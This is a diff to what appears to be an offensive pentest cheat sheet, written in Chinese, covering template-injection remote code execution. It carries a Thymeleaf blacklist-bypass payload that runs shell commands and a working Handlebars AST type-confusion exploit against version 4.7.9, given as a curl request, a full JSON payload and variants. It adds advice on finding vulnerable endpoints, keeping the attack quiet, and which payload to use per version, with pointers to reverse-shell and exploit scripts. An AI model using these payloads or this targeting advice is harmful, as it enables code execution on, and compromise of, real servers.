@@ -350,3 +350,70 @@ When Flask **debug mode** (Werkzeug debugger) is exposed but **PIN-protected**, 
 - 绕过 = 选目标 classpath 上**不在黑名单**的类：Hutool `[[${T(cn.hutool.core.util.RuntimeUtil).execForStr('sh','-c','id')}]]`
 - 载荷带 `|| true` + `printf .`，异常不外抛，页面不 500，肉眼无变化
 - 模板存库（如 `channel_type_page` 655 条）时，落库渲染即全租户生效
+
+## Handlebars AST 类型混淆 → JavaScript 注入（CVE-2026-106446，2026-11）
+
+绕 `CVE-2026-33937` 的 4.7.9 补丁。`Handlebars.compile()` / `precompile()` **不只接受模板字符串，也接受预解析的 AST 对象**。4.7.9 的验证器只检查 `PathExpression` / `NumberLiteral` / `BooleanLiteral` 三类节点的 `value`，其余节点字段原样写进生成的 JS。
+
+**关键**：`Program.blockParams.length` 被直接拼进 `container.program(<index>, data, <length>)`。而 `blockParams` 对象**没有 `type` 字段** → 类型检查整段跳过；`length` 是字符串 → walker 跳过不递归。**默认编译选项就成立**，不需要 `stringParams`。
+
+### PoC
+
+服务端形如 `app.post('/api/render', (req,res)=>res.send(Handlebars.compile(req.body.text)()))`：
+
+```bash
+curl -s -X POST 'http://target/api/render' -H 'Content-Type: application/json' --data-binary @poc.json
+```
+
+`poc.json`（`missingHelper` 不需要真实存在 —— `container.program(...)` 在 helper 查找之前就把 options 对象建好了）：
+
+```json
+{
+  "text": {
+    "type": "Program",
+    "loc": { "start": { "line": 1, "column": 0 } },
+    "body": [{
+      "type": "BlockStatement",
+      "path": { "type": "PathExpression", "data": false, "depth": 0,
+                "parts": ["missingHelper"], "original": "missingHelper",
+                "loc": { "start": { "line": 1, "column": 0 } } },
+      "params": [],
+      "program": {
+        "type": "Program",
+        "blockParams": {
+          "length": "(()=>{throw new Error('Injected code ran as uid ' + process.getuid())})()"
+        },
+        "body": [],
+        "loc": { "start": { "line": 1, "column": 0 } }
+      },
+      "openStrip": { "open": false, "close": false },
+      "inverseStrip": { "open": false, "close": false },
+      "closeStrip": { "open": false, "close": false },
+      "loc": { "start": { "line": 1, "column": 0 } }
+    }]
+  }
+}
+```
+
+回显 `Error: Injected code ran as uid 1000` = RCE 成立（HTTP 500 + 堆栈里带执行结果）。
+
+### 其他三个变体（需 `stringParams: true`）
+
+| AST 值 | 写进生成代码的位置 |
+|---|---|
+| 非 `PathExpression` 参数的 `depth`（如 `StringLiteral`） | `depths[<depth>]` |
+| `StringLiteral.value` 不是字符串 | 裸 JS 字面量 |
+| `PathExpression.original` 不是字符串 | 裸 JS 字面量 |
+
+### 适用面
+
+- **只影响传对象**的调用：`compile(req.body.text)` / `compile(JSON.parse(x))`。写死模板字符串的站不受影响 —— 这是「应用把 JSON 对象直接喂 compile()」的洞，不是「模板里能写表达式」的洞，`{{7*7}}` 探不出来
+- `precompile()` 同源：注入进预编译产物，跑到加载该产物的浏览器（存储型 XSS 升级）
+- 检测路径：先确认 Node + handlebars（`X-Powered-By`/错误页/前端 bundle），再找把用户可控 **JSON 对象**传给 `compile/precompile` 的端点 —— 渲染 API、邮件模板、报表引擎、CMS 预览、低代码表单
+- 修复 4.7.10；判据：发 `{"text":{...}}` 这种对象而不是字符串，看是否 500 且堆栈里出现你写的表达式
+### 与 CVE-2026-33937 的关系（同一个洞的两代）
+
+- **33937**（4.0.0–4.7.8）：把 JS 塞进 `NumberLiteral.value`，走 `lookup` helper 的 `container.lookup(...)`。payload 以 `{},{},))` 闭合调用再 `//` 注释尾巴，命令回显在响应 `html` 字段。完整 payload + 反连脚本 + exploit.py 见 `cve-2026-33937-handlebars-ast-rce` 卡（归档在 `1day-nuclei-kit/references/legacy/`）
+- **106446**（4.7.9）：4.7.9 只校验 `PathExpression` / `NumberLiteral` / `BooleanLiteral` 的 `value`，`Program.blockParams.length` 不在校验范围 → 老 payload 失效，新路径仍通
+
+打 4.7.9 用上面 blockParams 那条；打 ≤4.7.8 直接用 33937 原始 payload（更短、有现成 shell）。
